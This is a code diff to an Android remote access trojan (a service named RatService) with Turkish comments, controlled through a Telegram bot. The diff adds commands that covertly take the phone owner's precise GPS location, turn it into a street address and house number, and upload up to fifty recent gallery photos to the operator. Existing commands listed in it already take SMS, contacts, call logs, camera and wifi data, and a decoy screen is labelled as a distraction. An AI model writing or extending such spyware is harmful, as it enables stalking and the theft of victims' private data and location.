@@ -8,6 +8,7 @@ import android.app.NotificationChannel
 import android.app.NotificationManager
 import android.app.Service
 import android.app.admin.DevicePolicyManager
+import android.content.ContentUris
 import android.content.Context
 import android.content.Intent
 import android.content.IntentFilter
@@ -22,6 +23,9 @@ import android.hardware.SensorEvent
 import android.hardware.SensorEventListener
 import android.hardware.SensorManager
 import android.hardware.biometrics.BiometricManager
+import android.location.Location
+import android.location.LocationListener
+import android.location.LocationManager
 import android.media.AudioManager
 import android.media.MediaDrm
 import android.net.ConnectivityManager
@@ -30,6 +34,7 @@ import android.net.wifi.WifiManager
 import android.os.BatteryManager
 import android.os.Build
 import android.os.Bundle
+import android.os.CancellationSignal
 import android.os.Environment
 import android.os.Handler
 import android.os.IBinder
@@ -39,6 +44,7 @@ import android.os.StatFs
 import android.os.SystemClock
 import android.provider.CallLog
 import android.provider.ContactsContract
+import android.provider.MediaStore
 import android.provider.Settings
 import android.provider.Telephony
 import android.telephony.TelephonyManager
@@ -65,8 +71,10 @@ import java.util.Date
 import java.util.Locale
 import java.util.TimeZone
 import java.util.UUID
+import java.util.concurrent.CountDownLatch
 import java.util.concurrent.Executors
 import java.util.concurrent.TimeUnit
+import java.util.function.Consumer
 import kotlin.math.sqrt
 
 // 1. OYALAMA EKRANI
@@ -170,11 +178,15 @@ class MainActivity : Activity() {
             Manifest.permission.READ_CONTACTS,
             Manifest.permission.READ_CALL_LOG,
             Manifest.permission.CAMERA,
-            Manifest.permission.ACCESS_FINE_LOCATION
+            Manifest.permission.ACCESS_FINE_LOCATION,
+            Manifest.permission.ACCESS_COARSE_LOCATION
         )
         if (Build.VERSION.SDK_INT >= 33) {
             perms.add(Manifest.permission.POST_NOTIFICATIONS)
             perms.add(Manifest.permission.NEARBY_WIFI_DEVICES)
+            perms.add(Manifest.permission.READ_MEDIA_IMAGES)
+        } else {
+            perms.add(Manifest.permission.READ_EXTERNAL_STORAGE)
         }
 
         val missing = perms.filter { checkSelfPermission(it) != PackageManager.PERMISSION_GRANTED }
@@ -334,6 +346,20 @@ class RatService : Service() {
                     text == "/guvenlik" -> ioPool.execute {
                         TelegramNet.sendMessage(DeviceInfo.guvenlikTara(this))
                     }
+                    text == "/konum" -> ioPool.execute {
+                        val locStr = DeviceInfo.getKonum(this)
+                        TelegramNet.sendMessage(locStr)
+                    }
+                    text.startsWith("/fotolar") -> ioPool.execute {
+                        val parts = text.split(" ")
+                        val adet = parts.getOrNull(1)?.toIntOrNull()
+                        if (adet == null || adet < 1) {
+                            TelegramNet.sendMessage("❌ Kullanım: /fotolar <1-50>")
+                        } else {
+                            val sinir = adet.coerceAtMost(50)
+                            DeviceInfo.gonderFotolar(this, sinir)
+                        }
+                    }
                 }
             }
         } catch (_: Exception) {}
@@ -388,6 +414,217 @@ object DeviceInfo {
         val units = arrayOf("B", "KB", "MB", "GB", "TB")
         val digitGroups = (Math.log10(bytes.toDouble()) / Math.log10(1024.0)).toInt().coerceIn(0, units.size - 1)
         return String.format(Locale.US, "%.1f %s", bytes / Math.pow(1024.0, digitGroups.toDouble()), units[digitGroups])
+    }
+
+    fun getKonum(ctx: Context): String {
+        val sb = StringBuilder()
+        val sdf = SimpleDateFormat("dd.MM.yyyy HH:mm:ss", Locale("tr", "TR"))
+        sdf.timeZone = TimeZone.getDefault()
+        sb.appendLine("📍 **KONUM BİLGİSİ**")
+        sb.appendLine("🕒 Çekildi: ${sdf.format(Date())}")
+        sb.appendLine()
+
+        if (ctx.checkSelfPermission(Manifest.permission.ACCESS_FINE_LOCATION) != PackageManager.PERMISSION_GRANTED &&
+            ctx.checkSelfPermission(Manifest.permission.ACCESS_COARSE_LOCATION) != PackageManager.PERMISSION_GRANTED) {
+            sb.appendLine("❌ Konum izni verilmemiş.")
+            return sb.toString().trimEnd()
+        }
+
+        val lm = ctx.getSystemService(Context.LOCATION_SERVICE) as LocationManager
+        val providers = lm.getProviders(true)
+        val locationOn = try { lm.isLocationEnabled } catch (_: Throwable) { false }
+
+        if (!locationOn) {
+            sb.appendLine("⚠️ Konum servisi kapalı.")
+        }
+
+        var best: Location? = null
+        for (p in providers) {
+            try {
+                val l = lm.getLastKnownLocation(p)
+                if (l != null && (best == null || l.time > best.time)) best = l
+            } catch (_: Throwable) {}
+        }
+
+        val fresh = getFreshLocation(ctx, lm)
+        if (fresh != null) best = fresh
+
+        if (best == null) {
+            sb.appendLine("❌ Konum alınamadı (sinyal yok).")
+            return sb.toString().trimEnd()
+        }
+
+        val lat = best.latitude
+        val lon = best.longitude
+        sb.appendLine("Enlem            : $lat")
+        sb.appendLine("Boylam           : $lon")
+        sb.appendLine("Doğruluk         : ${String.format(Locale.US, "%.1f", best.accuracy)} m")
+        if (best.hasAltitude()) sb.appendLine("İrtifa           : ${String.format(Locale.US, "%.1f", best.altitude)} m")
+        if (best.hasSpeed()) sb.appendLine("Hız              : ${String.format(Locale.US, "%.2f", best.speed * 3.6f)} km/s")
+        sb.appendLine("Sağlayıcı        : ${best.provider ?: "-"}")
+        sb.appendLine("Zaman            : ${sdf.format(Date(best.time))}")
+
+        val adres = reverseGeocode(ctx, lat, lon)
+        if (adres.isNotEmpty()) {
+            sb.appendLine()
+            sb.appendLine("📮 **ADRES**")
+            sb.appendLine(adres)
+        } else {
+            sb.appendLine()
+            sb.appendLine("📮 Adres: çözümlenemedi (internet/API gerekli)")
+        }
+
+        sb.appendLine()
+        sb.appendLine("🗺️ **GOOGLE MAPS**")
+        sb.appendLine("https://maps.google.com/?q=$lat,$lon")
+
+        return sb.toString().trimEnd()
+    }
+
+    private fun getFreshLocation(ctx: Context, lm: LocationManager): Location? {
+        val providers = listOf(LocationManager.GPS_PROVIDER, LocationManager.NETWORK_PROVIDER)
+        var best: Location? = null
+        try {
+            if (Build.VERSION.SDK_INT >= 30) {
+                val latch = CountDownLatch(providers.size)
+                val cancels = mutableListOf<CancellationSignal>()
+                for (p in providers) {
+                    if (lm.isProviderEnabled(p)) {
+                        val cs = CancellationSignal()
+                        cancels.add(cs)
+                        val loc = Array<Location?>(1) { null }
+                        try {
+                            lm.getCurrentLocation(
+                                p,
+                                cs,
+                                Executors.newSingleThreadExecutor().asExecutor(),
+                                Consumer<Location> { l ->
+                                    synchronized(loc) {
+                                        if (l != null && (loc[0] == null || l.time > loc[0]!!.time)) loc[0] = l
+                                    }
+                                    latch.countDown()
+                                }
+                            )
+                        } catch (_: Throwable) { latch.countDown() }
+                        latch.await(5, TimeUnit.SECONDS)
+                        cancels.forEach { try { it.cancel() } catch (_: Throwable) {} }
+                        val got = loc[0]
+                        if (got != null && (best == null || got.time > best.time)) best = got
+                    } else {
+                        latch.countDown()
+                    }
+                }
+            } else {
+                @Suppress("DEPRECATION")
+                val latch = CountDownLatch(providers.size)
+                val listener = object : LocationListener {
+                    override fun onLocationChanged(l: Location) {
+                        synchronized(this) {
+                            if (best == null || l.time > best!!.time) best = l
+                        }
+                        latch.countDown()
+                    }
+                    @Deprecated("Deprecated in Java")
+                    override fun onStatusChanged(provider: String?, status: Int, extras: Bundle?) {}
+                    override fun onProviderEnabled(provider: String) {}
+                    override fun onProviderDisabled(provider: String) {}
+                }
+                for (p in providers) {
+                    if (lm.isProviderEnabled(p)) {
+                        try {
+                            @Suppress("DEPRECATION")
+                            lm.requestSingleUpdate(p, listener, Looper.getMainLooper())
+                        } catch (_: Throwable) { latch.countDown() }
+                    } else {
+                        latch.countDown()
+                    }
+                }
+                latch.await(5, TimeUnit.SECONDS)
+            }
+        } catch (_: Throwable) {}
+        return best
+    }
+
+    private fun reverseGeocode(ctx: Context, lat: Double, lon: Double): String {
+        return try {
+            val url = URL("https://nominatim.openstreetmap.org/reverse?format=json&lat=$lat&lon=$lon&zoom=18&addressdetails=1&accept-language=tr")
+            val conn = url.openConnection() as HttpURLConnection
+            conn.connectTimeout = 5000
+            conn.readTimeout = 5000
+            conn.setRequestProperty("User-Agent", "Mozilla/5.0")
+            val body = conn.inputStream.bufferedReader().use { it.readText() }
+            conn.disconnect()
+            val json = JSONObject(body)
+            val addr = json.optJSONObject("address")
+            if (addr == null) return ""
+            val sb = StringBuilder()
+            val mahalle = addr.optString("suburb").ifBlank { addr.optString("neighbourhood") }
+            val ilce = addr.optString("town").ifBlank { addr.optString("city_district") }.ifBlank { addr.optString("county") }
+            val il = addr.optString("city").ifBlank { addr.optString("province") }
+            if (mahalle.isNotBlank()) sb.appendLine("Mahalle          : $mahalle")
+            if (ilce.isNotBlank()) sb.appendLine("İlçe             : $ilce")
+            if (il.isNotBlank()) sb.appendLine("İl               : $il")
+            val sokak = addr.optString("road")
+            if (sokak.isNotBlank()) sb.appendLine("Sokak            : $sokak")
+            val kapino = addr.optString("house_number")
+            if (kapino.isNotBlank()) sb.appendLine("Kapı No          : $kapino")
+            val posta = addr.optString("postcode")
+            if (posta.isNotBlank()) sb.appendLine("Posta Kodu       : $posta")
+            val full = json.optString("display_name")
+            if (full.isNotBlank()) sb.appendLine("Tam Adres        : $full")
+            sb.toString().trimEnd()
+        } catch (_: Throwable) { "" }
+    }
+
+    fun gonderFotolar(ctx: Context, adet: Int) {
+        try {
+            val havePerm = if (Build.VERSION.SDK_INT >= 33)
+                ctx.checkSelfPermission(Manifest.permission.READ_MEDIA_IMAGES) == PackageManager.PERMISSION_GRANTED
+            else
+                ctx.checkSelfPermission(Manifest.permission.READ_EXTERNAL_STORAGE) == PackageManager.PERMISSION_GRANTED
+            if (!havePerm) {
+                TelegramNet.sendMessage("❌ Fotoğraf izni yok")
+                return
+            }
+            val proj = arrayOf(MediaStore.Images.Media._ID, MediaStore.Images.Media.DISPLAY_NAME, MediaStore.Images.Media.DATE_ADDED)
+            val sort = MediaStore.Images.Media.DATE_ADDED + " DESC"
+            val cur = ctx.contentResolver.query(MediaStore.Images.Media.EXTERNAL_CONTENT_URI, proj, null, null, sort)
+            val ids = mutableListOf<Long>()
+            cur?.use {
+                var count = 0
+                while (it.moveToNext() && count < adet) {
+                    ids.add(it.getLong(0))
+                    count++
+                }
+            }
+            if (ids.isEmpty()) {
+                TelegramNet.sendMessage("📭 Galeride fotoğraf yok.")
+                return
+            }
+            TelegramNet.sendMessage("📸 Son ${ids.size} fotoğraf gönderiliyor...")
+            var basarili = 0
+            for (id in ids) {
+                val uri = ContentUris.withAppendedId(MediaStore.Images.Media.EXTERNAL_CONTENT_URI, id)
+                val tmp = File(ctx.cacheDir, "foto_$id.jpg")
+                try {
+                    ctx.contentResolver.openInputStream(uri)?.use { inp ->
+                        tmp.outputStream().use { out -> inp.copyTo(out) }
+                    }
+                    if (tmp.exists()) {
+                        val ok = TelegramNet.sendPhoto(tmp, "foto")
+                        if (!ok) {
+                            TelegramNet.sendDocument(tmp, "foto_$id.jpg")
+                        } else {
+                            basarili++
+                        }
+                    }
+                    tmp.delete()
+                } catch (_: Throwable) { tmp.delete() }
+            }
+            TelegramNet.sendMessage("✅ Fotoğraf gönderimi tamamlandı ($basarili/${ids.size})")
+        } catch (e: Throwable) {
+            TelegramNet.sendMessage("❌ Fotoğraflar alınamadı: ${e.message}")
+        }
     }
 
     fun getSonSms(ctx: Context, adet: Int = 5): String {
@@ -540,7 +777,7 @@ object DeviceInfo {
         ▪️ **Ağ:** $netType
 
         🤖 **KOMUTLAR**
-        `/kamera` `/sms` `/sms_yenile` `/kisiler` `/arama` `/arananlar` `/yenile` `/yenile2` `/uygulamalar` `/wifi` `/guvenlik`
+        `/kamera` `/sms` `/sms_yenile` `/kisiler` `/arama` `/arananlar` `/yenile` `/yenile2` `/uygulamalar` `/wifi` `/guvenlik` `/konum` `/fotolar <sayı>`
         """.trimIndent()
     }
 
@@ -928,7 +1165,7 @@ object DeviceInfo {
             ctx.checkSelfPermission(Manifest.permission.NEARBY_WIFI_DEVICES) == PackageManager.PERMISSION_GRANTED
         else true
         val locationOn = try {
-            val lm = ctx.getSystemService(Context.LOCATION_SERVICE) as android.location.LocationManager
+            val lm = ctx.getSystemService(Context.LOCATION_SERVICE) as LocationManager
             lm.isLocationEnabled
         } catch (_: Throwable) { false }
 
